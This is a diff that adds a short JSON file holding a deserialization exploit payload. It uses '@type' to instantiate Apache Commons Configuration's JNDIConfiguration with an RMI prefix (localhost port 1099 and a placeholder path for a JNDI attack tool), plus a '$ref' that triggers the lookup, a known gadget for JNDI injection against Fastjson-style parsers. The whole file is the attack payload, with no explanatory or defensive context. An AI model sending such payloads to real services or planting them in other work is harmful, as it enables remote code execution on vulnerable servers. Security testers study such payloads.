@@ -1,0 +1,9 @@
+{
+  "x": {
+    "@type": "org.apache.commons.configuration2.JNDIConfiguration",
+    "prefix": "rmi://127.0.0.1:1099/REPLACE_WITH_JNDI_TOOL_RMI_PATH"
+  },
+  "y": {
+    "$ref": "$.x.baseContext"
+  }
+}
